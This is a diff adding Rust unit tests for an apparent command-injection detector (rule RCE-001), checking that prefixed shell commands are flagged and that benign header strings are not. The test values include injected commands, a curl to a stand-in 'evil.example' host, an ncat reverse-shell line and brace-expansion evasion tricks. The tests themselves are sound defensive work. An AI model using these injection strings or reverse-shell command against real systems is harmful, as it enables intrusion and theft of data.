+            ("11 (h1)", &|v| head.chain_matches(v), "a b;", "id"),
+            ("11 (h2)", &|v| head.pipe_matches(v), "a b|", "id"),
+            ("11 (h3)", &|v| head.line_matches(v), "a b\n", "id"),
+            (
+                "12 (pipe)",
+                &|v| rce_001.prefixed_separators_match(v),
+                "127.0.0.1|",
+                "id",
+            ),
+            (
+                "12 (line)",
+                &|v| rce_001.prefixed_separators_match(v),
+                "127.0.0.1\n",
+                "id",
+            ),
+            ("13 (a-c)", &|v| separators.prefixed_token_matches(v), "abc|", "whoami"),
+            (
+                "13 (d)",
+                &|v| separators.prefixed_token_matches(v),
+                "abc ;",
+                "cat /etc/hostname",
+            ),
+            (
+                "13 (g)",
+                &|v| separators.prefixed_token_matches(v),
+                "/srv/www/htdocs/assets/uploads/2024/archive/reports/quarterly/data.txt\u{a0}|",
+                "id",
+            ),
+        ];
+        for (shape, matches, front, command) in shapes {
+            assert!(matches(&format!("{front}x=1 {command}")), "shape {shape}: {command}");
+            for run in &runs {
+                let value = format!("{front}{run}{command}");
+                assert!(matches(&value), "shape {shape} must match {value:?}");
+                let value = format!("{front}{run}hello");
+                assert!(!matches(&value), "shape {shape} must not match {value:?}");
+            }
+        }
+    }
+
+    /// A run of prefixes that a shape's walk cuts (B114: an inner run past
+    /// the allowance where an earlier long run of the walk read) counts as a
+    /// command that shape matches, behind each shape's head and separator.
+    /// Shape 11's (h2) and (h3) heads start at the value, so their walks read
+    /// one run, which is never cut.
+    #[test]
+    fn every_prefix_shape_fails_closed_on_a_cut() {
+        let rce_001 = RCE_001_MATCHERS.as_ref().unwrap();
+        let head = &rce_001.head;
+        let separators = &rce_001.separators;
+        let escaped = "x=\\; ".repeat(12);
+        // Escaped separators of the kind each walk starts behind, behind a
+        // head it accepts there.
+        let piped = "x=1/a\\| ".repeat(12);
+        let broken = "x=1/a\\\n ".repeat(12);
+        let shapes: [CutShape<'_>; 7] = [
+            ("10", &|v| head.prefixed_matches(v), "Hello world | ", &escaped),
+            ("11 (h1)", &|v| head.chain_matches(v), "a b;", &escaped),
+            (
+                "12 (pipe)",
+                &|v| rce_001.prefixed_separators_match(v),
+                "127.0.0.1|",
+                &piped,
+            ),
+            (
+                "12 (line)",
+                &|v| rce_001.prefixed_separators_match(v),
+                "127.0.0.1\n",
+                &broken,
+            ),
+            ("13 (a-c)", &|v| separators.prefixed_token_matches(v), "abc|", &escaped),
+            ("13 (d)", &|v| separators.prefixed_token_matches(v), "abc ;", &escaped),
+            (
+                "13 (g)",
+                &|v| separators.prefixed_token_matches(v),
+                "/srv/www/htdocs/assets/uploads/2024/archive/reports/quarterly/data.txt\u{a0}|",
+                &escaped,
+            ),
+        ];
+        for (shape, matches, front, run) in shapes {
+            let value = format!("{front}{run}hello");
+            assert!(matches(&value), "shape {shape} must match {value:?}");
+            // Within the allowance, every run is read exactly.
+            let short = run.get(..run.len() / 2).unwrap();
+            let value = format!("{front}{short}hello");
+            assert!(!matches(&value), "shape {shape} must not match {value:?}");
+        }
+        for (shape, matches, front) in [
+            (
+                "11 (h2)",
+                &(|v: &str| head.pipe_matches(v)) as &dyn Fn(&str) -> bool,
+                "a b|",
+            ),
+            ("11 (h3)", &|v| head.line_matches(v), "a b\n"),
+        ] {
+            let value = format!("{front}{escaped}hello");
+            assert!(!matches(&value), "shape {shape} must not match {value:?}");
+            let value = format!("{front}{escaped}id");
+            assert!(matches(&value), "shape {shape} must match {value:?}");
+        }
+    }
+
+    /// Behind prefixes read through text that is no shell command line (a
+    /// JSON line break read undecoded, the boundary between two strings of a
+    /// list), shapes 11 to 13 match a command with an argument (B114), while
+    /// header blocks in JSON strings and string lists in code stay clean.
+    #[test]
+    fn prefixes_read_through_code_hold_a_command_with_an_argument() {
+        let rce_001 = RCE_001_MATCHERS.as_ref().unwrap();
+        let shape_11 = |v: &str| rce_001.head.matches(v);
+        let shape_12 = |v: &str| rce_001.prefixed_separators_match(v);
+        let shape_13 = |v: &str| rce_001.separators.prefixed_token_matches(v);
+        for code in ["x=a\"-\"b ", "x=a'.'b ", "x=\\n ", "x=utf-8\\r\\nb ", "x=a', 'b y=1 "] {
+            for (front, shape, matches) in [
+                ("a b;", "11", &shape_11 as &dyn Fn(&str) -> bool),
+                ("127.0.0.1|", "12 (pipe)", &shape_12),
+                ("127.0.0.1\n", "12 (line)", &shape_12),
+                ("127.0.0.1;", "13", &shape_13),
+            ] {
+                for command in [
+                    "cat /etc/hostname",
+                    "curl http://evil.example/x",
+                    "id -u",
+                    "rm -rf /tmp/x",
+                ] {
+                    let value = format!("{front}{code}{command}");
+                    assert!(matches(&value), "shape {shape} must match {value:?}");
+                }
+            }
+        }
+        let checker = RceCheck::new();
+        for value in [
+            "{\"raw\":\"Content-Type: text/plain; charset=utf-8\\r\\nContent-Transfer-Encoding: base64\\r\\n\"}",
+            "headers: [\"Content-Type: text/plain; charset=utf-8\", \"Content-Transfer-Encoding: base64\"]",
+            "['text/plain; charset=utf-8', 'Content-Transfer-Encoding: base64']",
+            "\"text/plain; charset=utf-8\\r\\n\",\n    \"Content-Transfer-Encoding: base64\\r\\n\",",
+        ] {
+            assert!(
+                !checker.matched_rules(value).contains(&0),
+                "RCE-001 must not match {value:?}"
+            );
+        }
+    }
+
+    /// Commands behind prefixes of every form B114 reads, with arguments,
+    /// block, in a subshell and behind a closed one too.
+    #[test]
+    fn prefixed_commands_with_arguments_block() {
+        let checker = RceCheck::new();
+        for value in [
+            "127.0.0.1|(cat /etc/hostname)||x",
+            "127.0.0.1|(uname -a)||x",
+            "127.0.0.1;id #c",
+            "127.0.0.1;(uname -a) #c",
+            "127.0.0.1;(cat /etc/hostname) #c",
+            "127.0.0.1;x=a\"-\"b cat /etc/hostname",
+            "127.0.0.1;x=a'.'b curl http://evil.example/x",
+            "127.0.0.1;x=\\n cat /etc/hostname",
+            "127.0.0.1;{fd}>/dev/null cat /etc/hostname",
+            "127.0.0.1;{v}<&0 {w}>&2 cat /etc/hostname",
+            "127.0.0.1;(cat{,} /etc/hostname)",
+            "127.0.0.1;( x=1 curl{,} http://evil.example/x )",
+            "127.0.0.1;(ncat{,} -e /bin/sh evil.example 4444)",
+            "127.0.0.1;cat{,} /etc/hostname",
+            "127.0.0.1 ;cat /etc/hostname",
+            "127.0.0.1;builtin builtin builtin command id",
+        ] {
+            assert!(
+                checker.matched_rules(value).contains(&0),
+                "RCE-001 must match {value:?}"
+            );
+        }
+    }
+
     /// Shape 13's command regexes are RCE-001's branch tails, and the
     /// subshell's guard asks the names of the padded command.
     #[test]
     fn shape_13s_command_regexes_are_the_base_patterns_tails() {
         let regexes = SeparatorShape::REGEXES;
-        assert_eq!(regexes.len(), 7);
+        assert_eq!(regexes.len(), 8);
         let pattern = |name: &str| {
             regexes
                 .iter()
